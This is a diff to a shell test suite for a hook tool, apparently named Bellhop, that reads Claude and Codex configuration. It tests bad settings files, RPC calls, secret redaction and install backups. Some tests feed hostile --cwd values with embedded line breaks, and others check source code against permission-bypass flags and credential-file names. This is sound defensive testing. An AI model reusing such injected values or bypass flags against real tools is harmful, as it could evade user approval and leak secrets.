+rm -f "$HCSET" "$HCH/.claude/settings.local.json" "$T/hc-homelink"; mv "$HCH/real-settings.json" "$HCSET"
+
+# A blank project, local or user file is {} and no failure; it never hides the user's values.
+: > "$HP/.claude/settings.json"; printf ' \n\t\r\n' > "$HP/.claude/settings.local.json"
+runhc read claude --cwd "$HP"
+check "harness-config/claude: blank project and local files: exit 0" test $rc -eq 0
+check "harness-config/claude: blank project and local files are ok and set nothing; the user's value stands" hjq "[(f['layer'],f['state']) for f in d['files']]==[('local','ok'),('project','ok'),('user','ok')] and R[('claude.model',None)]['origin']=='user' and [l['layer'] for l in R[('claude.model',None)]['layers']]==['user']"
+rm -f "$HP/.claude/settings.local.json" "$HP/.claude/settings.json"
+
+# A folder with far more entries than the cap, a few of them agent files: the walk stops at the cap, so it
+# lists fewer than all 500 of them. (How many it finds depends on the order the file system returns.)
+rm -rf "$HCH/.claude/agents"; mkdir -p "$HCH/.claude/agents"
+python3 -I - "$HCH/.claude/agents" <<'PY'
+import os, sys
+d = sys.argv[1]
+for i in range(20000):
+    open(os.path.join(d, "a%05d.md" % i if i % 40 == 0 else "f%05d.txt" % i), "w").close()
+PY
+check "harness-config/claude: the agents fixture holds 500 .md files among 20000" test "$(ls "$HCH/.claude/agents" | grep -c '\.md$')" = 500 -a "$(ls "$HCH/.claude/agents" | wc -l | tr -d ' ')" = 20000
+runhc read claude
+check "harness-config/claude: a folder of 20000 entries is cut at the cap, not walked to its end (fewer than the 500 agent files listed)" hjq "len(R[('claude.agentFiles',None)]['value']['list'])<500"
+rm -rf "$HCH/.claude/agents"
+
+# A project file that is broken, a FIFO or too large costs only its own layer.
+printf '{"model":' > "$HP/.claude/settings.json"
+rm -f "$HP/.claude/settings.local.json"; mkfifo "$HP/.claude/settings.local.json"
+runhc read claude --cwd "$HP"
+check "harness-config/claude: a project FIFO and a broken project file do not block or fail the read" test $rc -eq 0
+check "harness-config/claude: the FIFO is unreadable, the broken file invalid, the user file still read" hjq "[(f['layer'],f['state']) for f in d['files']]==[('local','unreadable'),('project','invalid'),('user','ok')] and R[('claude.model',None)]['origin']=='user'"
+rm -f "$HP/.claude/settings.local.json"; head -c 2097152 /dev/zero | tr '\0' ' ' > "$HP/.claude/settings.local.json"
+runhc read claude --cwd "$HP"
+check "harness-config/claude: a 2 MB project file is unreadable, the read goes on" hjq "d['files'][0]['state']=='unreadable' and d['files'][2]['state']=='ok'"
+rm -f "$HP/.claude/settings.local.json" "$HP/.claude/settings.json"
+
+# The user's file: missing is a snapshot, the rest are the contract's exits.
+mv "$HCSET" "$HCH/held.json"
+runhc read claude
+check "harness-config/claude: no user file: exit 0, version empty, state missing" hjq "d['version']=='' and d['files']==[{'layer':'user','path':'$HCH/.claude/settings.json','state':'missing'}]"
+ln -s "$HCH/nowhere.json" "$HCSET"
+runhc read claude
+check "harness-config/claude: a dangling symlink is a missing file" hjq "d['version']=='' and d['files'][0]['state']=='missing'"
+rm -f "$HCSET"
+for badjson in '{"model":' '{"a":1,}' '[]' $'\v' 'x'; do
+  printf '%s' "$badjson" > "$HCSET"
+  runhc read claude
+  hfail "harness-config/claude: user file '$badjson' is not an object of valid JSON" 3
+done
+for blank in '' ' ' $'\n' $' \t\r\n '; do
+  printf '%s' "$blank" > "$HCSET"
+  runhc read claude
+  blankname="bytes $(printf '%s' "$blank" | od -An -tx1 | tr -s ' ' | sed 's/^ //')"
+  check "harness-config/claude: a blank user file (${blankname}): exit 0" test $rc -eq 0
+  check "harness-config/claude: a blank user file (${blankname}): the file is ok and sets no model" hjq "d['files']==[{'layer':'user','path':'$HCH/.claude/settings.json','state':'ok'}] and R[('claude.model',None)].get('value') is None"
+done
+rm -f "$HCSET"; mkfifo "$HCSET"
+runhc read claude
+check "harness-config/claude: a FIFO as the user file does not block" test $rc -ne 999
+hfail "harness-config/claude: a FIFO as the user file" 6
+rm -f "$HCSET"; head -c 2097152 /dev/zero | tr '\0' ' ' > "$HCSET"
+runhc read claude
+hfail "harness-config/claude: a 2 MB user file" 6
+# Under the 1 MB read limit, but each list is printed twice (its value and its layer's), so the snapshot is over 1 MB.
+rm -f "$HCSET"
+python3 -I - "$HCSET" <<'PY'
+import json, sys
+big = ["x" * 400 + str(i) for i in range(500)]
+json.dump({"permissions": {"allow": big, "ask": big, "deny": big, "additionalDirectories": big}}, open(sys.argv[1], "w"))
+PY
+check "harness-config/claude: the large file is under 1 MB itself" test "$(wc -c < "$HCSET" | tr -d ' ')" -lt 1048576
+runhc read claude
+hfail "harness-config/claude: a snapshot over 1 MB" 6
+check "harness-config/claude: a snapshot over 1 MB says so" grep -q 'over 1 MB' "$T/hc.err"
+rm -f "$HCSET"; mkdir "$HCSET"
+runhc read claude
+hfail "harness-config/claude: a folder as the user file" 6
+rmdir "$HCSET"; printf '{"model":"opus"}' > "$HCSET"; chmod 000 "$HCSET"
+runhc read claude
+if [ "$(id -u)" -ne 0 ]; then hfail "harness-config/claude: a user file with no read permission" 6; fi
+chmod 600 "$HCSET"; rm -f "$HCSET"; mv "$HCH/held.json" "$HCSET"
+
+# --- Arguments
+for argset in "" "write" "read" "read gemini" "read claude --nope" "read claude --cwd" "read claude --models --models" "read claude --cwd /tmp --cwd /tmp" "read codex extra" "read CLAUDE"; do
+  # shellcheck disable=SC2086
+  runhc $argset
+  hfail "harness-config/args: '$argset'" 2
+done
+check "harness-config/args: Codex was never started for a bad argument" test ! -e "$T/fake-calls.log"
+
+# Hostile --cwd, for each harness: exit 2, nothing read, Codex never started, and the value is not echoed.
+# A NUL cannot be passed in an argument; the check for it is in the code and a newline stands for the rest.
+LONGDIR="$(printf '/%01999d' 0)"
+: > "$HCH/afile"
+# These two folders exist, so only the rule on line breaks refuses them.
+mkdir -p "$HCH/with-newline"$'\n'"SECRET-CWD-ECHO" "$HCH/with-return"$'\r'"SECRET-CWD-ECHO"
+cwdnames=("relative" "dot-relative" "empty" "newline in an existing folder name" "carriage return in an existing folder name" "2000 bytes" "a file" "missing folder" "root and a newline")
+cwdvalues=("proj" "./x" "" "$HCH/with-newline"$'\n'"SECRET-CWD-ECHO" "$HCH/with-return"$'\r'"SECRET-CWD-ECHO" "$LONGDIR" "$HCH/afile" "$HCH/missing-folder" "/"$'\n')
+for harness in claude codex; do
+  for i in "${!cwdnames[@]}"; do
+    runhc read "$harness" --cwd "${cwdvalues[$i]}"
+    hfail "harness-config/cwd $harness: ${cwdnames[$i]}" 2
+    check "harness-config/cwd $harness: Codex was never started for: ${cwdnames[$i]}" test ! -e "$T/fake-calls.log" -a ! -e "$T/fake-methods.log"
+  done
+done
+
+# --- Codex
+mkdir -p "$HCX/agents" "$HCX/rules"
+check "harness-config/fixtures: the Codex home holds nothing but the folders the test made" test -z "$(ls -A "$HCX" | grep -v -e '^agents$' -e '^rules$')"
+printf 'x' > "$HCX/agents/reviewer.toml"; printf 'x' > "$HCX/agents/notes.md"; printf 'x' > "$HCX/rules/default.rules"
+printf 'model = "gpt-6.2-sol"\n' > "$HCX/config.toml"
+export BELLHOP_TEST_SECRET_TOKEN=x
+runhc read codex --cwd "$HP" --models
+unset BELLHOP_TEST_SECRET_TOKEN
+check "harness-config/codex --models: exit 0" test $rc -eq 0
+check "harness-config/codex --models: stdout is one line, stderr is empty" bash -c "[ \"\$(wc -l < '$T/hc.out' | tr -d ' ')\" = 1 ] && [ ! -s '$T/hc.err' ]"
+check "harness-config/codex --models: the fake saw no unknown method or parameter" test ! -e "$T/fake-bad.log"
+check "harness-config/codex --models: the calls, in order: handshake, config, profiles (two pages), requirements, then models (two pages)" test "$(hmethods)" = "initialize initialized config/read permissionProfile/list permissionProfile/list configRequirements/read model/list model/list"
+check "harness-config/codex --models: config/read asks for the layers and the folder's real path" test "$(hparams config/read)" = "{\"cwd\": \"$HPR\", \"includeLayers\": true}"
+check "harness-config/codex --models: permissionProfile/list gets the same folder, then the cursor" test "$(hparams permissionProfile/list)" = "{\"cwd\": \"$HPR\"}
+{\"cursor\": \"page2\", \"cwd\": \"$HPR\"}"
+check "harness-config/codex --models: configRequirements/read takes null parameters" test "$(hparams configRequirements/read)" = "null"
+check "harness-config/codex --models: model/list is asked with limit 100, no hidden, then the cursor" test "$(cat "$T/modellist.log")" = '{"includeHidden": false, "limit": 100}
+{"cursor": "page2", "includeHidden": false, "limit": 100}'
+check "harness-config/codex --models: the child was started with app-server and nothing else" test "$(cat "$T/fake-calls.log")" = "app-server"
+check "harness-config/codex --models: the child saw an allowlisted environment (secret dropped, CODEX_HOME passed)" bash -c "
+  [ -s '$T/fake-env.txt' ] && ! grep -qx BELLHOP_TEST_SECRET_TOKEN '$T/fake-env.txt' && grep -qx CODEX_HOME '$T/fake-env.txt'"
+check "harness-config/codex --models: version, the folder as given, the layers" hjq "d['v']==1 and d['harness']=='codex' and d['version']=='sha256:user0001' and d['cwd']=='$HP' and [(f['layer'],f['path'],f['state']) for f in d['files']]==[('project','/Users/you/work/site/.codex/config.toml','missing'),('user','$HCX/config.toml','ok'),('managed','$T/hc-no-system/config.toml','missing')] and d['blind']==[]"
+check "harness-config/codex --models: a value with its origin and each layer, highest first" hjq "R[('codex.model',None)]['value']=={'string':'gpt-6.2-astra'} and R[('codex.model',None)]['origin']=='project' and [(l['layer'],l['value']['string']) for l in R[('codex.model',None)]['layers']]==[('project','gpt-6.2-astra'),('user','gpt-6.2-sol')]"
+check "harness-config/codex --models: the models, the hidden one dropped, the default marked" hjq "[(m['id'],m['isDefault']) for m in d['models']]==[('acct-pro',True),('acct-mini',False)]"
+check "harness-config/codex --models: the profiles of both pages with their allowed flag" hjq "[(p['id'],p['allowed']) for p in d['profiles']]==[(':workspace',True),(':read-only',False),('corp',True)]"
+check "harness-config/codex --models: requirements hold the four allow-lists and nothing else, a granular policy by name" hjq "d['requirements']=={'allowedApprovalPolicies':['on-request','granular'],'allowedWebSearchModes':['disabled','cached'],'allowedPermissionProfiles':{':workspace':True}}"
+check "harness-config/codex --models: agent and rule file names, by their own suffix" bash -c "grep -q reviewer.toml '$T/hc.out' && grep -q default.rules '$T/hc.out' && ! grep -q notes.md '$T/hc.out'"
+check "harness-config/codex --models: nothing was written to the Codex home" test -z "$(ls -A "$HCX" | grep -v -e '^agents$' -e '^rules$' -e '^config.toml$')"
+check "harness-config/codex --models: a layer's file that is not there is missing, one that is there is ok" hjq "[f['state'] for f in d['files']]==['missing','ok','missing']"
+
+# Without --models model/list is never sent; without --cwd no folder is sent anywhere.
+runhc read codex
+check "harness-config/codex without --models: exit 0" test $rc -eq 0
+check "harness-config/codex without --models: model/list is never sent" test "$(hmethods)" = "initialize initialized config/read permissionProfile/list permissionProfile/list configRequirements/read" -a ! -e "$T/modellist.log"
+check "harness-config/codex without --cwd: config/read carries no folder" test "$(hparams config/read)" = '{"includeLayers": true}'
+check "harness-config/codex without --cwd: permissionProfile/list carries no folder" test "$(hparams permissionProfile/list | head -1)" = '{}'
+check "harness-config/codex without --models: no models, and no cwd in the snapshot" hjq "d['models']==[] and 'cwd' not in d and d['harness']=='codex' and len(d['profiles'])==3"
+
+# Partial failures leave their part empty and the read standing.
+setapp() { printf '%s' "$1" > "$T/app-mode"; }
+setapp error
+runhc read codex --models
+check "harness-config/codex: model/list failing: exit 0 with no models, the rest intact" hjq "$rc==0 and d['models']==[] and len(d['profiles'])==3 and d['requirements'] is not None"
+check "harness-config/codex: model/list failing: one note on stderr, no reply text" bash -c "[ \"\$(wc -l < '$T/hc.err' | tr -d ' ')\" = 1 ] && ! grep -q 'not signed in' '$T/hc.err'"
+rm -f "$T/app-mode"
+hsmode profiles error
+runhc read codex --models
+check "harness-config/codex: permissionProfile/list failing: exit 0, no profiles, models and requirements intact" hjq "$rc==0 and d['profiles']==[] and len(d['models'])==2 and d['requirements'] is not None"
+hsmode profiles loop
+runhc read codex --models
+check "harness-config/codex: a profile list that never ends is cut at 10 pages: exit 0" test $rc -eq 0
+check "harness-config/codex: a profile list that never ends: 10 pages asked" test "$(hparams permissionProfile/list | wc -l | tr -d ' ')" = 10
+check "harness-config/codex: a profile list that never ends: no profiles" hjq "d['profiles']==[] and len(d['models'])==2"
+rm -f "$HS/profiles.mode"; hsmode requirements error
+runhc read codex --models
+check "harness-config/codex: configRequirements/read failing: exit 0 and no requirements" hjq "$rc==0 and 'requirements' not in d and len(d['profiles'])==3"
+rm -f "$HS/requirements.mode"; printf '{"requirements": null}' > "$HS/requirements.json"
+runhc read codex
+check "harness-config/codex: requirements null: no requirements" hjq "$rc==0 and 'requirements' not in d"
+hsfixtures
+
+# A number Foundation cannot hold. In config/read it fails the read at once (exit 5), not after the time
+# limit; in a reply that only fills a part of the snapshot it costs that part.
+python3 -I - "$HS/config-read.json" <<'PY'
+import sys
+p = sys.argv[1]
+t = open(p).read().replace('"approval_policy":"on-request",', '"model_context_window":1e400,"approval_policy":"on-request",', 1)
+open(p, "w").write(t)
+PY
+check "harness-config/codex: the fixture does hold 1e400" grep -q 1e400 "$HS/config-read.json"
+runhc read codex
+hfail "harness-config/codex: 1e400 in config/read" 5
+check "harness-config/codex: 1e400 fails as an unreadable reply, not as a timeout" grep -q 'reply this version does not read' "$T/hc.err"
+hsfixtures
+printf '{"data":[{"id":"big","allowed":true,"x":1e400}],"nextCursor":null}' > "$HS/profiles-1.json"
+runhc read codex
+check "harness-config/codex: 1e400 in permissionProfile/list: exit 0, no profiles, the rest intact" hjq "$rc==0 and d['profiles']==[] and d['version']=='sha256:user0001'"
+hsfixtures
+
+# The failures with their own exit.
+HC_CODEX="" runhc read codex
+hfail "harness-config/codex: no Codex program" 4
+check "harness-config/codex: no Codex program is named in the line" grep -q 'no codex program' "$T/hc.err"
+HC_CODEX="$T/missing-codex" runhc read codex
+hfail "harness-config/codex: a Codex path that is not executable counts as no Codex" 4
+hsmode config error
+runhc read codex
+hfail "harness-config/codex: config/read answers an error" 5
+check "harness-config/codex: the server's message is not repeated" bash -c "! grep -q SECRET- '$T/hc.err'"
+hsmode config exit
+runhc read codex
+hfail "harness-config/codex: the app-server exits during config/read" 5
+rm -f "$HS/config.mode"
+printf '{"config":{"model":"x"}}' > "$HS/config-read.json"
+runhc read codex
+hfail "harness-config/codex: a config/read reply with no origins (not the documented shape)" 5
+hsfixtures
+sed -i.bak 's/"profile":null/"profile":"work"/' "$HS/config-read.json"; rm -f "$HS/config-read.json.bak"
+runhc read codex
+hfail "harness-config/codex: a user layer that carries a profile (Bellhop never passes --profile)" 5
+hsfixtures
+hsmode config hang
+runhc read codex
+hfail "harness-config/codex: an app-server that never answers is stopped at its limit" 5
+check "harness-config/codex: the silent app-server was killed" dead "$T/fake-app-pid"
+rm -f "$HS/config.mode"
+# Each answer comes 4.5 s late, inside the 10 s a call may take. config/read is answered at 9 s, inside the
+# 12 s limit on the whole exchange, and permissionProfile/list would be answered at 13.5 s, after it. Only the
+# overall limit can stop that call at 12 s: its own limit would allow it until 19.5 s, and a run with no overall
+# limit gets the profiles. So the read goes on with no profiles (and no requirements, the time being spent).
+# This run takes 12 s.
+printf '4.5' > "$HS/delay"
+runhc read codex
+check "harness-config/codex: slow answers: exit 0, the config read at 9 s is kept, and no profiles came before the overall limit" hjq "$rc==0 and d['version']=='sha256:user0001' and d['profiles']==[] and 'requirements' not in d"
+check "harness-config/codex: slow answers: the profile list is the call the overall limit stopped" bash -c "grep -q 'permissionProfile/list failed (codex app-server did not answer in time)' '$T/hc.err' && [ \"\$(cut -f1 '$T/fake-methods.log' | paste -sd' ' -)\" = 'initialize initialized config/read permissionProfile/list' ]"
+check "harness-config/codex: slow answers: the slow app-server was killed" dead "$T/fake-app-pid"
+rm -f "$HS/delay"
+
+# A reply Codex could send within the 2 MB reply cap can still print as more than 1 MB: each list is printed as
+# the value and again as its layer's. That is exit 5, with nothing on stdout.
+python3 -I - "$HS/config-read.json" "$HCX/config.toml" <<'PY'
+import json, sys
+names = ["n%03d" % i + "x" * 350 for i in range(500)]
+table = {n: True for n in names}
+cfg = {"plugins": table, "apps": table, "features": table, "project_doc_fallback_filenames": names}
+layer = {"name": {"type": "user", "file": sys.argv[2], "profile": None}, "version": "sha256:big", "config": cfg}
+open(sys.argv[1], "w").write(json.dumps({"config": cfg, "origins": {}, "layers": [layer]}))
+PY
+check "harness-config/codex: the large reply is under the 2 MB reply cap" test "$(wc -c < "$HS/config-read.json" | tr -d ' ')" -lt 2097152
+runhc read codex
+hfail "harness-config/codex: a snapshot over 1 MB" 5
+check "harness-config/codex: a snapshot over 1 MB says so" grep -q 'over 1 MB' "$T/hc.err"
+hsfixtures
+
+# A Codex home that does not exist is not set up: a snapshot with no config file, and Codex is not started
+# (it would create the folder and its databases because a page was opened).
+NOHOME="$T/hc-no-codex-home"
+HC_CODEX_HOME="$NOHOME" runhc read codex --cwd "$HP" --models
+check "harness-config/codex: no Codex home: exit 0, stderr empty" bash -c "[ $rc -eq 0 ] && [ ! -s '$T/hc.err' ]"
+check "harness-config/codex: no Codex home: Codex was never started" test ! -e "$T/fake-calls.log" -a ! -e "$T/fake-methods.log"
+check "harness-config/codex: no Codex home: the folder was not created" test ! -e "$NOHOME"
+check "harness-config/codex: no Codex home: the user file is missing, nothing is read, the folder is repeated" hjq "d['harness']=='codex' and d['version']=='' and d['cwd']=='$HP' and d['files']==[{'layer':'user','path':'$NOHOME/config.toml','state':'missing'}] and all(x.get('value') is None for x in d['readings']) and d['models']==[] and d['profiles']==[] and 'requirements' not in d"
+ln -s "$T/hc-nowhere" "$T/hc-dangling-home"
+HC_CODEX_HOME="$T/hc-dangling-home" runhc read codex
+check "harness-config/codex: a Codex home that is a dangling link is not set up either, and nothing is created through it" bash -c "[ $rc -eq 0 ] && [ ! -e '$T/fake-calls.log' ] && [ ! -e '$T/hc-nowhere' ]"
+rm -f "$T/hc-dangling-home"
+HC_CODEX="" HC_CODEX_HOME="$NOHOME" runhc read codex
+hfail "harness-config/codex: no Codex program is still exit 4 when there is no home" 4
+# A program that is executable but cannot be started (its interpreter is not there) is a failure to start.
+printf '#!/nonexistent/bellhop-interpreter\n' > "$T/hc-bad-codex"; chmod +x "$T/hc-bad-codex"
+HC_CODEX="$T/hc-bad-codex" runhc read codex
+hfail "harness-config/codex: a Codex that cannot be started, with its home there" 5
+check "harness-config/codex: a Codex that cannot be started is named as such" grep -q 'could not start codex app-server' "$T/hc.err"
+rm -f "$T/hc-bad-codex"
+
+# --- Everything the hook printed, in every run above, holds no secret.
+check "harness-config/secrets: the runs printed something to search" test -s "$T/hc.all"
+check "harness-config/secrets: no fake secret (Claude env, apiKeyHelper, hook and status line commands; Codex MCP env and headers, instructions, providers, requirements, a server's error text, a hostile --cwd) appears on stdout or stderr of any run" bash -c "! grep -q SECRET- '$T/hc.all'"
+check "harness-config/rules: no source file names auth.json" bash -c "! grep -rq 'auth\\.json' Sources"
+check "harness-config/rules: harness-config builds no permission flag" bash -c "! grep -qE -e '--dangerously|--permission-mode|-a never' Sources/BellhopHook/HarnessConfig.swift Sources/BellhopHook/CodexRPC.swift"
+check "harness-config/rules: Codex is started with app-server and nothing else" bash -c "[ \"\$(grep -c 'arguments = ' Sources/BellhopHook/CodexRPC.swift)\" = 1 ] && grep -q 'arguments = \\[\"app-server\"\\]' Sources/BellhopHook/CodexRPC.swift"
+rm -rf "${HCH:?}" "${HCX:?}" "${HS:?}" "${HP:?}"; rm -f "$T/app-mode" "$T/hc.all"
 
 echo "== await: the phone-approval waiter against a fake app on decide.sock"
 DSOCK="$SUPPORT/decide.sock"
@@ -793,7 +1455,7 @@ echo "== await: a process that listens, forks and execs the expected binary (lis
 cp /bin/sleep "$T/expected-app"; codesign -s - -f "$T/expected-app" >/dev/null 2>&1
 cat > "$T/execpeer.py" <<'PY'
 import os, select, socket, sys, time
-path, target, inherit, out, pids = sys.argv[1:6]
+path, target, inherit, out, pids, ready, conns = sys.argv[1:8]
 s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
 s.bind(path); s.listen(8)
 if inherit == "1": s.set_inheritable(True)
@@ -812,19 +1474,28 @@ if child == 0:
             if not b: break
             line += b
         open(out, "ab").write(line + b"\n")
+        open(conns, "a").write("accepted, %d bytes received\n" % len(line))
         try: c.sendall(b'{"d":"allow"}\n')
         except OSError: pass
         c.close()
 open(pids, "a").write("%d\n" % os.getpid())
+open(ready, "w").close()
 os.execv(target, [target, "60"])
 PY
 for inherit in 0 1; do
-  rm -f "$DSOCK" "$T/exec.out" "$T/exec.pids"; : > "$T/exec.out"; : > "$T/exec.pids"
-  python3 -I "$T/execpeer.py" "$DSOCK" "$T/expected-app" $inherit "$T/exec.out" "$T/exec.pids" &
+  rm -f "$DSOCK" "$T/exec.out" "$T/exec.pids" "$T/exec.ready" "$T/exec.conns"; : > "$T/exec.out"; : > "$T/exec.pids"; : > "$T/exec.conns"
+  python3 -I "$T/execpeer.py" "$DSOCK" "$T/expected-app" $inherit "$T/exec.out" "$T/exec.pids" "$T/exec.ready" "$T/exec.conns" &
   EXECPEER=$!
-  sleep 0.8
+  # Without a listener the hook exits 0 just as it does for a refused peer, so wait until the
+  # socket is listening and the parent has exec'd the expected binary.
+  execed() { [ -e "$T/exec.ready" ] && [ "$(ps -o comm= -p $EXECPEER | sed 's|.*/||')" = "expected-app" ]; }
+  for _ in $(seq 600); do execed && break; sleep 0.05; done
+  execed || { echo "exec peer failed to start"; exit 2; }
   out="$(BELLHOP_APP_PATH="$T/expected-app" "$HOOK" await <<<"$PERM" 2>&1)"; rc=$?
   check "exec after listen (listener inherited by the exec: $inherit): stdout empty, exit 0" test $rc -eq 0 -a -z "$out"
+  # The peer logs each accept, after the hook has left; the hook connects before it checks the peer.
+  for _ in $(seq 600); do [ -s "$T/exec.conns" ] && break; sleep 0.05; done
+  check "exec after listen (inherited $inherit): the hook connected and sent nothing (refused after the connect)" test "$(cat "$T/exec.conns")" = "accepted, 0 bytes received"
   check "exec after listen (inherited $inherit): the answerer never saw the request" bash -c "! grep -q s-await '$T/exec.out'"
   check "exec after listen (inherited $inherit): the parent really is the expected executable now" test "$(ps -o comm= -p $EXECPEER | sed 's|.*/||')" = "expected-app"
   kill $EXECPEER $(cat "$T/exec.pids") 2>/dev/null; wait $EXECPEER 2>/dev/null; rm -f "$DSOCK"
@@ -1105,7 +1776,6 @@ check "install: settings.json is byte-identical to the pre-approval output" cmp 
 cp "$SETTINGS" "$T/s1.json"
 S1_BACKUPS=$(backups)
 
-sleep 1.1
 "$HOOK" approve-install claude >"$T/o" 2>&1; rc=$?
 check "approve-install claude: exit 0" test $rc -eq 0
 "$HOOK" status >"$T/o2" 2>&1; src=$?
@@ -1132,29 +1802,25 @@ for ev,gs in d['hooks'].items():
     ofast=[x for g in o['hooks'][ev] for x in g['hooks'] if x.get('command','').endswith('bellhop-hook\\'')]
     assert fast==ofast and all(x['timeout']==5 for x in fast),ev"
 check "approve-install claude: user hooks preserved" cmpj same "$SETTINGS" "$T/original.json"
-check "approve-install claude: backed up first, byte-identical to the file before" bash -c "[ \"\$(ls '$CLAUDE'/settings.json.bellhop-backup-* | wc -l | tr -d ' ')\" = $((S1_BACKUPS+1)) ] && cmp -s '$T/s1.json' \"\$(ls '$CLAUDE'/settings.json.bellhop-backup-* | sort | tail -1)\""
-cp "$SETTINGS" "$T/s2.json"; B2=$(backups)
+check "approve-install claude: backed up first, byte-identical to the file before" bash -c "[ \"\$(ls '$CLAUDE'/settings.json.bellhop-backup-* | wc -l | tr -d ' ')\" = $((S1_BACKUPS+1)) ] && cmp -s '$T/s1.json' \"\$(ls '$CLAUDE'/settings.json.bellhop-backup-* | sort -V | tail -1)\""
+cp "$SETTINGS" "$T/s2.json"; backup_names > "$T/s2.names"
 "$HOOK" approve-install claude >/dev/null 2>&1; rc=$?
-check "approve-install claude twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/s2.json' && [ $B2 = $(backups) ]"
-sleep 1.1
+check "approve-install claude twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/s2.json' && ls '$CLAUDE'/settings.json.bellhop-backup-* | cmp -s - '$T/s2.names'"
 "$HOOK" install >/dev/null 2>&1; rc=$?
 check "install keeps an existing await entry" test $rc -eq 0 -a "$(awaits "$SETTINGS")" = "1 PermissionRequest:320" -a "$(cmpj count "$SETTINGS")" = "14"
-sleep 1.1
 "$HOOK" approve-uninstall claude >/dev/null 2>&1; rc=$?
 check "approve-uninstall claude: exit 0, the await entry is gone" test $rc -eq 0 -a "$(awaits "$SETTINGS")" = "0 "
 check "approve-uninstall claude: the 13 fast-path entries remain" test "$(cmpj count "$SETTINGS")" = "13"
 "$HOOK" status >/dev/null 2>&1; rc=$?
 check "approve-uninstall claude: status still 0" test $rc -eq 0
 check "approve-uninstall claude: settings.json restored to the previous bytes" cmp -s "$SETTINGS" "$T/s1.json"
-cp "$SETTINGS" "$T/s3.json"; B3=$(backups)
+cp "$SETTINGS" "$T/s3.json"; backup_names > "$T/s3.names"
 "$HOOK" approve-uninstall claude >/dev/null 2>&1; rc=$?
-check "approve-uninstall claude twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/s3.json' && [ $B3 = $(backups) ]"
+check "approve-uninstall claude twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/s3.json' && ls '$CLAUDE'/settings.json.bellhop-backup-* | cmp -s - '$T/s3.names'"
 unset SWIFT_DETERMINISTIC_HASHING
 
 # uninstall removes both, and nothing else of the user's.
-sleep 1.1
 "$HOOK" approve-install claude >/dev/null 2>&1
-sleep 1.1
 "$HOOK" uninstall >/dev/null 2>&1; rc=$?
 check "uninstall with an await entry: exit 0, both entries gone" test $rc -eq 0 -a "$(cmpj count "$SETTINGS")" = "0" -a "$(awaits "$SETTINGS")" = "0 "
 check "uninstall with an await entry: other hooks untouched" python3 -I -c "
@@ -1220,7 +1886,6 @@ echo "== phone approval: Codex hooks.json"
 rm -rf "$CX"; mkdir -p "$CX"; cp "$T/cx-seed.json" "$HJ"
 "$HOOK" codex-install >/dev/null 2>&1   # exit 4: no codex binary
 cp "$HJ" "$T/cxa1.json"; CXB=$(cxbackups "$HJ")
-sleep 1.1
 "$HOOK" approve-install codex >"$T/o" 2>&1; rc=$?
 check "approve-install codex without a binary: exit 4 (the existing table), says not found" bash -c "[ $rc -eq 4 ] && grep -q 'not found' '$T/o'"
 check "approve-install codex: one entry on PermissionRequest, timeout 140" test "$(awaits "$HJ" ' codex-await')" = "1 PermissionRequest:140"
@@ -1235,10 +1900,10 @@ d=json.load(open('$HJ'))['hooks'];o=json.load(open('$T/cxa1.json'))['hooks']
 for ev in o:
     f=lambda h:[x for g in h[ev] for x in g['hooks'] if not x.get('command','').endswith('codex-await')]
     assert f(d)==f(o),ev"
-check "approve-install codex: backed up first, byte-identical to the file before" bash -c "[ \"\$(ls '$HJ'.bellhop-backup-* | wc -l | tr -d ' ')\" = $((CXB+1)) ] && cmp -s '$T/cxa1.json' \"\$(ls '$HJ'.bellhop-backup-* | sort | tail -1)\""
-cp "$HJ" "$T/cxa2.json"; CXB=$(cxbackups "$HJ")
+check "approve-install codex: backed up first, byte-identical to the file before" bash -c "[ \"\$(ls '$HJ'.bellhop-backup-* | wc -l | tr -d ' ')\" = $((CXB+1)) ] && cmp -s '$T/cxa1.json' \"\$(ls '$HJ'.bellhop-backup-* | sort -V | tail -1)\""
+cp "$HJ" "$T/cxa2.json"; cxbackup_names "$HJ" > "$T/cxa2.names"
 "$HOOK" approve-install codex >/dev/null 2>&1; rc=$?
-check "approve-install codex twice: exit 4, no byte changed, no new backup" bash -c "[ $rc -eq 4 ] && cmp -s '$HJ' '$T/cxa2.json' && [ $CXB = $(cxbackups "$HJ") ]"
+check "approve-install codex twice: exit 4, no byte changed, no new backup" bash -c "[ $rc -eq 4 ] && cmp -s '$HJ' '$T/cxa2.json' && ls '$HJ'.bellhop-backup-* | cmp -s - '$T/cxa2.names'"
 "$HOOK" codex-install >/dev/null 2>&1; rc=$?
 check "codex-install keeps the await entry and changes no bytes (it stays last)" bash -c "[ $rc -eq 4 ] && cmp -s '$HJ' '$T/cxa2.json'"
 "$HOOK" codex-install >/dev/null 2>&1
@@ -1246,14 +1911,12 @@ check "codex-install again: still no bytes changed" cmp -s "$HJ" "$T/cxa2.json"
 check "codex-install: ten fast-path entries, one await entry" test "$(cmpj count "$HJ")" = "11" -a "$(awaits "$HJ" ' codex-await')" = "1 PermissionRequest:140"
 "$HOOK" codex-status >"$T/o" 2>&1; rc=$?
 check "codex-status does not count the await entry as an event (10/10 installed, exit 4: no binary)" bash -c "[ $rc -eq 4 ] && grep -q '10/10' '$T/o'"
-sleep 1.1
 "$HOOK" approve-uninstall codex >/dev/null 2>&1; rc=$?
 check "approve-uninstall codex: exit 0, await entry gone, ten fast-path entries remain" test $rc -eq 0 -a "$(awaits "$HJ" ' codex-await')" = "0 " -a "$(cmpj count "$HJ")" = "10"
 check "approve-uninstall codex: back to the previous bytes" cmp -s "$HJ" "$T/cxa1.json"
-cp "$HJ" "$T/cxa3.json"; CXB=$(cxbackups "$HJ")
+cp "$HJ" "$T/cxa3.json"; cxbackup_names "$HJ" > "$T/cxa3.names"
 "$HOOK" approve-uninstall codex >/dev/null 2>&1; rc=$?
-check "approve-uninstall codex twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$HJ' '$T/cxa3.json' && [ $CXB = $(cxbackups "$HJ") ]"
-sleep 1.1
